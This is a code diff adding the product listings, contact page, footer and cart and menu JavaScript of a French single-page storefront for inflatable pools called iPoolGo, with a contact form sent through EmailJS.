+                            <p>Pour toute la famille</p>
+                        </div>
+                        <div class="products-grid">
+                            ${getProductCard('Piscine familiale 305cm', '89.99', null, 'https://th.bing.com/th/id/OIP.UdzVnAiVLNvlHBFhte2afAHaHa?w=183&h=183&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3', '305cm', '4 pers.', 'Meilleure vente')}
+                            ${getProductCard('Piscine familiale 366cm', '129.99', null, 'https://th.bing.com/th/id/OIP.nQqger4m6LGCqpAkXpDUXQHaJ4?w=123&h=180&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3', '366cm', '5 pers.', 'Nouveau')}
+                            ${getProductCard('Piscine familiale 427cm', '159.99', '179.99', 'https://th.bing.com/th/id/OIP.Db2niEzBAM7PU-sMoX9MZQHaHa?w=180&h=181&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3', '427cm', '6 pers.', '-10%')}
+                            ${getProductCard('Piscine familiale 488cm', '199.99', null, 'https://th.bing.com/th/id/OIP.BgJQhxEH8oh0Hwo83ahzyQHaHa?w=180&h=181&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3', '488cm', '8 pers.', 'Premium')}
+                        </div>
+                        <div style="text-align: center; margin-top: 40px;">
+                            <button class="btn-buy" onclick="showAccueil()" style="padding: 12px 30px;">
+                                <i class="fas fa-arrow-left"></i> Retour à l'accueil
+                            </button>
+                        </div>
+                    </div>
+                </section>
+                <footer>
+                    <div class="container">
+                        <div class="footer-content">
+                            <div class="footer-logo">
+                                <img src="https://th.bing.com/th/id/OIP.976bjoYrdpF2fXRG2rWg2wAAAA?w=328&h=67&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3" alt="iPoolGo" onclick="showAccueil()">
+                            </div>
+                            <div class="footer-links">
+                                <a onclick="showAccueil()">Accueil</a>
+                                <a onclick="showPiscines()">Piscines</a>
+                                <a onclick="showAccessoires()">Accessoires</a>
+                                <a onclick="showContact()">Contact</a>
+                            </div>
+                            <div class="footer-social">
+                                <a href="#"><i class="fab fa-facebook"></i></a>
+                                <a href="#"><i class="fab fa-instagram"></i></a>
+                                <a href="#"><i class="fab fa-twitter"></i></a>
+                                <a href="#"><i class="fab fa-pinterest"></i></a>
+                            </div>
+                            <div class="footer-bottom">
+                                <p>&copy; 2025 iPoolGo - Vente de piscines gonflables. Tous droits réservés.</p>
+                            </div>
+                        </div>
+                    </div>
+                </footer>
+            `;
+        }
+
+        function getGrandesPiscinesContent() {
+            return `
+                <section class="section">
+                    <div class="container">
+                        <div class="section-title">
+                            <h2>Grandes piscines</h2>
+                            <p>Pour nager et se détendre</p>
+                        </div>
+                        <div class="products-grid">
+                            ${getProductCard('Grande piscine 457cm', '199.99', null, 'https://th.bing.com/th/id/OIP.fXGeeyzJvT4GyaCFWdDHlgAAAA?w=115&h=180&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3', '457cm', '6 pers.', 'Nouveau')}
+                            ${getProductCard('Grande piscine 518cm', '249.99', '299.99', 'https://th.bing.com/th/id/OIP.xIAhgqiXkjNJ4kGJGjSPCwHaJ4?w=119&h=180&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3', '518cm', '8 pers.', '-15%')}
+                            ${getProductCard('Grande piscine 549cm', '299.99', null, 'https://th.bing.com/th/id/OIP.tx7nDp6015d1L2b8M-d6xAHaFj?w=245&h=184&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3', '549cm', '10 pers.', 'Premium')}
+                            ${getProductCard('Grande piscine 610cm', '349.99', null, 'https://th.bing.com/th/id/OIP.n4EiiNT9bMaV7BE3yMB8gAHaKr?w=129&h=184&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3', '610cm', '12 pers.', 'Exclusif')}
+                        </div>
+                        <div style="text-align: center; margin-top: 40px;">
+                            <button class="btn-buy" onclick="showAccueil()" style="padding: 12px 30px;">
+                                <i class="fas fa-arrow-left"></i> Retour à l'accueil
+                            </button>
+                        </div>
+                    </div>
+                </section>
+                <footer>
+                    <div class="container">
+                        <div class="footer-content">
+                            <div class="footer-logo">
+                                <img src="https://th.bing.com/th/id/OIP.976bjoYrdpF2fXRG2rWg2wAAAA?w=328&h=67&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3" alt="iPoolGo" onclick="showAccueil()">
+                            </div>
+                            <div class="footer-links">
+                                <a onclick="showAccueil()">Accueil</a>
+                                <a onclick="showPiscines()">Piscines</a>
+                                <a onclick="showAccessoires()">Accessoires</a>
+                                <a onclick="showContact()">Contact</a>
+                            </div>
+                            <div class="footer-social">
+                                <a href="#"><i class="fab fa-facebook"></i></a>
+                                <a href="#"><i class="fab fa-instagram"></i></a>
+                                <a href="#"><i class="fab fa-twitter"></i></a>
+                                <a href="#"><i class="fab fa-pinterest"></i></a>
+                            </div>
+                            <div class="footer-bottom">
+                                <p>&copy; 2025 iPoolGo - Vente de piscines gonflables. Tous droits réservés.</p>
+                            </div>
+                        </div>
+                    </div>
+                </footer>
+            `;
+        }
+
+        function getPiscinesContent() {
+            return `
+                <section class="section">
+                    <div class="container">
+                        <div class="section-title">
+                            <h2>Toutes nos piscines</h2>
+                            <p>Découvrez notre sélection complète</p>
+                        </div>
+                        <div class="products-grid">
+                            ${getProductCard('Piscine enfant 122cm', '29.99', '39.99', 'https://th.bing.com/th/id/OIP.ICjuJQLJEwgOHGEdBKJb5wHaJ7?w=129&h=180&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3', '122cm', '2-6 ans', '-20%')}
+                            ${getProductCard('Piscine familiale 305cm', '89.99', null, 'https://th.bing.com/th/id/OIP.UdzVnAiVLNvlHBFhte2afAHaHa?w=183&h=183&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3', '305cm', '4 pers.', 'Meilleure vente')}
+                            ${getProductCard('Grande piscine 457cm', '199.99', null, 'https://th.bing.com/th/id/OIP.n4EiiNT9bMaV7BE3yMB8gAHaKr?w=129&h=184&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3', '457cm', '6 pers.', 'Nouveau')}
+                        </div>
+                        <div style="text-align: center; margin-top: 40px;">
+                            <button class="btn-buy" onclick="showAccueil()" style="padding: 12px 30px;">
+                                <i class="fas fa-arrow-left"></i> Retour à l'accueil
+                            </button>
+                        </div>
+                    </div>
+                </section>
+                <footer>
+                    <div class="container">
+                        <div class="footer-content">
+                            <div class="footer-logo">
+                                <img src="https://th.bing.com/th/id/OIP.976bjoYrdpF2fXRG2rWg2wAAAA?w=328&h=67&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3" alt="iPoolGo" onclick="showAccueil()">
+                            </div>
+                            <div class="footer-links">
+                                <a onclick="showAccueil()">Accueil</a>
+                                <a onclick="showPiscines()">Piscines</a>
+                                <a onclick="showAccessoires()">Accessoires</a>
+                                <a onclick="showContact()">Contact</a>
+                            </div>
+                            <div class="footer-social">
+                                <a href="#"><i class="fab fa-facebook"></i></a>
+                                <a href="#"><i class="fab fa-instagram"></i></a>
+                                <a href="#"><i class="fab fa-twitter"></i></a>
+                                <a href="#"><i class="fab fa-pinterest"></i></a>
+                            </div>
+                            <div class="footer-bottom">
+                                <p>&copy; 2025 iPoolGo - Vente de piscines gonflables. Tous droits réservés.</p>
+                            </div>
+                        </div>
+                    </div>
+                </footer>
+            `;
+        }
+
+        function getAccessoiresContent() {
+            return `
+                <section class="section">
+                    <div class="container">
+                        <div class="section-title">
+                            <h2>Accessoires</h2>
+                            <p>Complétez votre équipement</p>
+                        </div>
+                        <div class="products-grid">
+                            ${getProductCard('Filtre à sable', '49.99', null, 'https://th.bing.com/th/id/OIP.2jysK7BTsv7vFINrVur2OgHaHa?w=173&h=180&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3', '4m³/h', '230V', 'Essentiel')}
+                            ${getProductCard('Bâche de protection', '29.99', '39.99', 'https://th.bing.com/th/id/OIP.SNxsrdaF5hPKM0EweSZ7kwHaHa?w=209&h=209&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3', 'UV', 'Imperméable', '-20%')}
+                            ${getProductCard('Échelle inox', '39.99', null, 'https://th.bing.com/th/id/OIP.JpaaupK3CuluaKhCFYEcgQAAAA?w=115&h=184&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3', '120cm', '150kg', 'Sécurité')}
+                        </div>
+                        <div style="text-align: center; margin-top: 40px;">
+                            <button class="btn-buy" onclick="showAccueil()" style="padding: 12px 30px;">
+                                <i class="fas fa-arrow-left"></i> Retour à l'accueil
+                            </button>
+                        </div>
+                    </div>
+                </section>
+                <footer>
+                    <div class="container">
+                        <div class="footer-content">
+                            <div class="footer-logo">
+                                <img src="https://th.bing.com/th/id/OIP.976bjoYrdpF2fXRG2rWg2wAAAA?w=328&h=67&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3" alt="iPoolGo" onclick="showAccueil()">
+                            </div>
+                            <div class="footer-links">
+                                <a onclick="showAccueil()">Accueil</a>
+                                <a onclick="showPiscines()">Piscines</a>
+                                <a onclick="showAccessoires()">Accessoires</a>
+                                <a onclick="showContact()">Contact</a>
+                            </div>
+                            <div class="footer-social">
+                                <a href="#"><i class="fab fa-facebook"></i></a>
+                                <a href="#"><i class="fab fa-instagram"></i></a>
+                                <a href="#"><i class="fab fa-twitter"></i></a>
+                                <a href="#"><i class="fab fa-pinterest"></i></a>
+                            </div>
+                            <div class="footer-bottom">
+                                <p>&copy; 2025 iPoolGo - Vente de piscines gonflables. Tous droits réservés.</p>
+                            </div>
+                        </div>
+                    </div>
+                </footer>
+            `;
+        }
+
+        function getContactContent() {
+            return `
+                <section class="contact-section">
+                    <div class="container">
+                        <div class="section-title fade-up">
+                            <h2>Contactez-nous</h2>
+                            <p>Nous sommes à votre écoute 7j/7</p>
+                        </div>
+                        
+                        <div class="contact-container">
+                            <div class="contact-info">
+                                <h2>Parlons de vos besoins</h2>
+                                <p>Une question sur nos piscines ? Besoin d'un conseil pour choisir le bon modèle ? Notre équipe est là pour vous aider !</p>
+                                
+                                <div class="contact-details">
+                                    <div class="contact-detail-item">
+                                        <i class="fas fa-map-marker-alt"></i>
+                                        <div class="detail">
+                                            <h4>Adresse</h4>
+                                            <p>123 rue du Commerce<br>75001 Paris, France</p>
+                                        </div>
+                                    </div>
+                                    
+                                    <div class="contact-detail-item">
+                                        <i class="fas fa-phone"></i>
+                                        <div class="detail">
+                                            <h4>Téléphone</h4>
+                                            <p>01 23 45 67 89<br>Lun-Ven : 9h-18h</p>
+                                        </div>
+                                    </div>
+                                    
+                                    <div class="contact-detail-item">
+                                        <i class="fas fa-envelope"></i>
+                                        <div class="detail">
+                                            <h4>Email</h4>
+                                            <p>contact@ipoolgo.fr<br>support@ipoolgo.fr</p>
+                                        </div>
+                                    </div>
+                                    
+                                    <div class="contact-detail-item">
+                                        <i class="fas fa-clock"></i>
+                                        <div class="detail">
+                                            <h4>Horaires</h4>
+                                            <p>Lundi - Vendredi : 9h - 18h<br>Samedi : 10h - 17h</p>
+                                        </div>
+                                    </div>
+                                </div>
+                            </div>
+                            
+                            <div class="contact-form">
+                                <form id="contactForm" onsubmit="submitContact(event)">
+                                    <div class="form-group">
+                                        <label for="name">Nom complet *</label>
+                                        <input type="text" id="name" name="name" required placeholder="Votre nom">
+                                    </div>
+                                    
+                                    <div class="form-group">
+                                        <label for="email">Email *</label>
+                                        <input type="email" id="email" name="email" required placeholder="votre@email.com">
+                                    </div>
+                                    
+                                    <div class="form-group">
+                                        <label for="phone">Téléphone</label>
+                                        <input type="tel" id="phone" name="phone" placeholder="06 12 34 56 78">
+                                    </div>
+                                    
+                                    <div class="form-group">
+                                        <label for="subject">Sujet *</label>
+                                        <select id="subject" name="subject" required>
+                                            <option value="">Choisissez un sujet</option>
+                                            <option value="info">Demande d'information</option>
+                                            <option value="commande">Question sur une commande</option>
+                                            <option value="produit">Information produit</option>
+                                            <option value="livraison">Livraison</option>
+                                            <option value="autre">Autre</option>
+                                        </select>
+                                    </div>
+                                    
+                                    <div class="form-group">
+                                        <label for="message">Message *</label>
+                                        <textarea id="message" name="message" required placeholder="Votre message..."></textarea>
+                                    </div>
+                                    
+                                    <button type="submit" class="submit-btn">
+                                        <i class="fas fa-paper-plane"></i> Envoyer le message
+                                    </button>
+                                </form>
+                            </div>
+                            
+                            <div class="map-container">
+                                <iframe src="https://www.google.com/maps/embed?pb=!1m18!1m12!1m3!1d2624.991440608209!2d2.292292615674477!3d48.85837360866188!2m3!1f0!2f0!3f0!3m2!1i1024!2i768!4f13.1!3m3!1m2!1s0x47e66e2964e34e2d%3A0x8ddca9ee380ef7e0!2sTour%20Eiffel!5e0!3m2!1sfr!2sfr!4v1647891234567!5m2!1sfr!2sfr" allowfullscreen="" loading="lazy"></iframe>
+                            </div>
+                        </div>
+                        
+                        <div style="text-align: center; margin-top: 40px;">
+                            <button class="btn-buy" onclick="showAccueil()" style="padding: 12px 30px;">
+                                <i class="fas fa-arrow-left"></i> Retour à l'accueil
+                            </button>
+                        </div>
+                    </div>
+                </section>
+                <footer>
+                    <div class="container">
+                        <div class="footer-content">
+                            <div class="footer-logo">
+                                <img src="https://th.bing.com/th/id/OIP.SlMO_4HOeZP871F67b4t4AAAAA?w=147&h=150&c=7&r=0&o=7&dpr=1.3&pid=1.7&rm=3" alt="iPoolGo" onclick="showAccueil()">
+                            </div>
+                            <div class="footer-links">
+                                <a onclick="showAccueil()">Accueil</a>
+                                <a onclick="showPiscines()">Piscines</a>
+                                <a onclick="showAccessoires()">Accessoires</a>
+                                <a onclick="showContact()">Contact</a>
+                            </div>
+                            <div class="footer-social">
+                                <a href="#"><i class="fab fa-facebook"></i></a>
+                                <a href="#"><i class="fab fa-instagram"></i></a>
+                                <a href="#"><i class="fab fa-twitter"></i></a>
+                                <a href="#"><i class="fab fa-pinterest"></i></a>
+                            </div>
+                            <div class="footer-bottom">
+                                <p>&copy; 2025 iPoolGo - Vente de piscines gonflables. Tous droits réservés.</p>
+                            </div>
+                        </div>
+                    </div>
+                </footer>
+            `;
+        }
+
+        // Fonction pour générer une carte produit
+        function getProductCard(name, price, oldPrice, image, feature1, feature2, badge) {
+            const oldPriceHtml = oldPrice ? `<span class="old-price">${oldPrice}€</span>` : '';
+            const badgeHtml = badge ? `<span class="product-badge">${badge}</span>` : '';
+            
+            return `
+                <div class="product-card" data-name="${name}" data-price="${price}" data-image="${image}">
+                    <div class="product-image">
+                        <img src="${image}" alt="${name}">
+                        ${badgeHtml}
+                    </div>
+                    <div class="product-info">
+                        <h3>${name}</h3>
+                        <p class="product-description">Piscine gonflable de qualité</p>
+                        <div class="product-features">
+                            <span><i class="fas fa-ruler"></i> ${feature1}</span>
+                            <span><i class="fas fa-users"></i> ${feature2}</span>
+                        </div>
+                        <div class="product-price">
+                            <div>
+                                <span class="amount">${price}€</span>
+                                ${oldPriceHtml}
+                            </div>
+                        </div>
+                        <div class="product-actions">
+                            <button class="btn-buy" onclick="buyNow('${name}', ${price}, '${image}')">Acheter</button>
+                            <button class="btn-cart" onclick="addToCart('${name}', ${price}, '${image}')">Ajouter</button>
+                        </div>
+                    </div>
+                </div>
+            `;
+        }
+
+        // Fonction pour soumettre le formulaire de contact
+        function submitContact(event) {
+            event.preventDefault();
+            
+            const formData = {
+                name: document.getElementById('name').value,
+                email: document.getElementById('email').value,
+                phone: document.getElementById('phone').value,
+                subject: document.getElementById('subject').value,
+                message: document.getElementById('message').value
+            };
+
+            // Envoyer l'email via EmailJS
+            emailjs.send('service_1e6588a', 'template_u0r0yzi', {
+                to_email: 'ipoolgo4@gmail.com',
+                from_name: formData.name,
+                from_email: formData.email,
+                phone: formData.phone,
+                subject: formData.subject,
+                message: formData.message
+            }).then(() => {
+                showNotification('Message envoyé !', 'Nous vous répondrons dans les plus brefs délais.', 'success');
+                document.getElementById('contactForm').reset();
+            }).catch((error) => {
+                console.error('Erreur:', error);
+                showNotification('Erreur', 'Une erreur est survenue. Veuillez réessayer.', 'error');
+            });
+        }
+
+        // Initialiser la page au chargement
+        function initPage() {
+            updateCartDisplay();
+            
+            // Observer les animations
+            const observerOptions = {
+                threshold: 0.2,
+                rootMargin: '0px 0px -50px 0px'
+            };
+
+            const observer = new IntersectionObserver((entries) => {
+                entries.forEach(entry => {
+                    if (entry.isIntersecting) {
+                        entry.target.classList.add('visible');
+                        
+                        if (entry.target.classList.contains('category-card') || 
+                            entry.target.classList.contains('product-card')) {
+                            entry.target.style.transitionDelay = Math.random() * 0.3 + 's';
+                        }
+                    }
+                });
+            }, observerOptions);
+
+            document.querySelectorAll('.category-card, .product-card, .fade-up, .section-title, .feature-item, .review-card, .contact-detail-item, .contact-form').forEach(el => {
+                observer.observe(el);
+            });
+
+            // Smooth scroll pour les ancres
+            document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+                anchor.addEventListener('click', function (e) {
+                    e.preventDefault();
+                    const target = document.querySelector(this.getAttribute('href'));
+                    if (target) {
+                        target.scrollIntoView({
+                            behavior: 'smooth',
+                            block: 'start'
+                        });
+                    }
+                    // Fermer le menu si ouvert
+                    navMenu.classList.remove('active');
+                    menuToggle.innerHTML = '<i class="fas fa-bars"></i>';
+                });
+            });
+        }
+
+        // Mise à jour de l'affichage du panier
+        function updateCartDisplay() {
+            const cartCount = document.getElementById('cartCount');
+            const cartCountSmall = document.getElementById('cartCountSmall');
+            const cartItems = document.getElementById('cartItems');
+            const cartFooter = document.getElementById('cartFooter');
+            const cartTotal = document.getElementById('cartTotal');
+
+            // Mettre à jour les compteurs
+            const totalItems = cart.reduce((sum, item) => sum + item.quantity, 0);
+            if (cartCount) cartCount.textContent = totalItems;
+            if (cartCountSmall) cartCountSmall.textContent = totalItems;
+
+            // Afficher les articles
+            if (cart.length === 0) {
+                if (cartItems) {
+                    cartItems.innerHTML = `
+                        <div class="cart-empty">
+                            <i class="fas fa-shopping-cart" style="font-size: 48px; color: #ccc; margin-bottom: 20px;"></i>
+                            <p>Votre panier est vide</p>
+                        </div>
+                    `;
+                }
+                if (cartFooter) cartFooter.style.display = 'none';
+            } else {
+                let html = '';
+                let total = 0;
+
+                cart.forEach((item, index) => {
+                    total += item.price * item.quantity;
+                    html += `
+                        <div class="cart-item">
+                            <div class="cart-item-image">
+                                <img src="${item.image}" alt="${item.name}">
+                            </div>
+                            <div class="cart-item-details">
+                                <div class="cart-item-title">${item.name}</div>
+                                <div class="cart-item-price">${item.price}€</div>
+                                <div class="cart-item-quantity">
+                                    <button onclick="updateQuantity(${index}, ${item.quantity - 1})">-</button>
+                                    <span>${item.quantity}</span>
+                                    <button onclick="updateQuantity(${index}, ${item.quantity + 1})">+</button>
+                                    <span class="cart-item-remove" onclick="removeFromCart(${index})">
+                                        <i class="fas fa-trash"></i>
+                                    </span>
+                                </div>
+                            </div>
+                        </div>
+                    `;
+                });
+
+                if (cartItems) cartItems.innerHTML = html;
+                if (cartTotal) cartTotal.textContent = total.toFixed(2) + '€';
+                if (cartFooter) cartFooter.style.display = 'block';
+            }
+
+            // Sauvegarder dans localStorage
+            localStorage.setItem('cart', JSON.stringify(cart));
+        }
+
+        // Ajouter au panier (sans ouvrir automatiquement)
+        function addToCart(name, price, image) {
+            const existingItem = cart.find(item => item.name === name);
+
+            if (existingItem) {
+                existingItem.quantity++;
+            } else {
+                cart.push({
+                    name: name,
+                    price: price,
+                    image: image,
+                    quantity: 1
+                });
+            }
+
+            updateCartDisplay();
+            
+            // Animation de confirmation
+            const buttons = document.querySelectorAll('.btn-cart');
+            buttons.forEach(btn => {
+                if (btn.closest('.product-card')?.querySelector('h3')?.textContent === name) {
+                    btn.textContent = '✓ Ajouté';
+                    btn.style.background = '#4CAF50';
+                    btn.style.color = 'white';
+                    setTimeout(() => {
+                        btn.textContent = 'Ajouter';
+                        btn.style.background = '';
+                        btn.style.color = '';
+                    }, 1000);
+                }
+            });
+
+            showNotification('Article ajouté', `${name} a été ajouté à votre panier`, 'success');
+        }
+
+        // Acheter maintenant - redirige vers la page de paiement
+        function buyNow(name, price, image) {
+            // Vider le panier et ajouter uniquement cet article
+            cart = [{
+                name: name,
+                price: price,
+                image: image,
+                quantity: 1
+            }];
+            updateCartDisplay();
+            
+            // Rediriger vers la page de paiement
+            showCheckoutPage();
+        }
+
+        // Mettre à jour la quantité
+        function updateQuantity(index, newQuantity) {
+            if (newQuantity <= 0) {
+                removeFromCart(index);
+            } else {
+                cart[index].quantity = newQuantity;
+                updateCartDisplay();
+            }
+        }
+
+        // Retirer du panier
+        function removeFromCart(index) {
+            cart.splice(index, 1);
+            updateCartDisplay();
+        }
+
+        // Ouvrir le panier
+        function openCart() {
+            document.getElementById('cartModal').classList.add('active');
+            document.getElementById('overlay').classList.add('active');
+        }
+
+        // Fermer le panier
+        function closeCart() {
+            document.getElementById('cartModal').classList.remove('active');
+            document.getElementById('overlay').classList.remove('active');
+        }
+
+        // Menu hamburger
+        const menuToggle = document.getElementById('menuToggle');
+        const navMenu = document.getElementById('navMenu');
+
+        menuToggle.addEventListener('click', (e) => {
+            e.stopPropagation();
+            navMenu.classList.toggle('active');
+            menuToggle.innerHTML = navMenu.classList.contains('active') ? 
+                '<i class="fas fa-times"></i>' : '<i class="fas fa-bars"></i>';
+        });
+
+        // Fermer le menu quand on clique sur un lien ou à l'extérieur
+        document.querySelectorAll('.nav-menu a').forEach(link => {
+            link.addEventListener('click', () => {
+                navMenu.classList.remove('active');
+                menuToggle.innerHTML = '<i class="fas fa-bars"></i>';
+            });
+        });
+
+        document.addEventListener('click', (e) => {
+            if (!navMenu.contains(e.target) && !menuToggle.contains(e.target)) {
+                navMenu.classList.remove('active');
+                menuToggle.innerHTML = '<i class="fas fa-bars"></i>';
+            }
+        });
+
+        // Header scroll effect
+        window.addEventListener('scroll', () => {
+            const header = document.getElementById('header');
+            if (window.scrollY > 50) {
+                header.classList.add('header-scrolled');
+            } else {
+                header.classList.remove('header-scrolled');
+            }
+
+            // Bouton retour en haut
+            const backToTop = document.getElementById('backToTop');
+            if (window.scrollY > 500) {
+                backToTop.classList.add('visible');
+            } else {
+                backToTop.classList.remove('visible');
+            }
+        });
+
+        // Événements du panier
+        document.getElementById('cartFloat').addEventListener('click', openCart);
+        document.getElementById('cartClose').addEventListener('click', closeCart);
+        document.getElementById('overlay').addEventListener('click', closeCart);
+        document.getElementById('cartLink').addEventListener('click', (e) => {
+            e.preventDefault();
+            openCart();
+        });
+
+        // Bouton retour en haut
+        document.getElementById('backToTop').addEventListener('click', () => {
+            window.scrollTo({
+                top: 0,
+                behavior: 'smooth'
+            });
+        });
+
+        // Charger l'accueil au démarrage
+        showAccueil();
+    </script>
+</body>
+</html>
